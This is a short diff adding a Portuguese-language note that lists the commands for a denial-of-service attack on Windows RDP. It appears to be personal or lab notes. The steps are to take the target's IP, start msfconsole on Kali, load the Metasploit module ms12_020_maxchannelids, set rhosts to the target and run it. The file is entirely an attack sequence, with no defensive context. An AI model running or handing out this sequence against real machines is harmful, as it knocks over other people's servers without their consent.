@@ -1,0 +1,10 @@
+Sequência de comandos:
+-> pegar ip do alvo
+
+Ataque DoS por RDP
+ - kali:
+    -> msfconsole
+    -> search rdp
+    -> use auxiliary/dos/windows/rdp/mc12_020_maxchannelids
+        -> set rhosts (ip alvo)
+        -> run
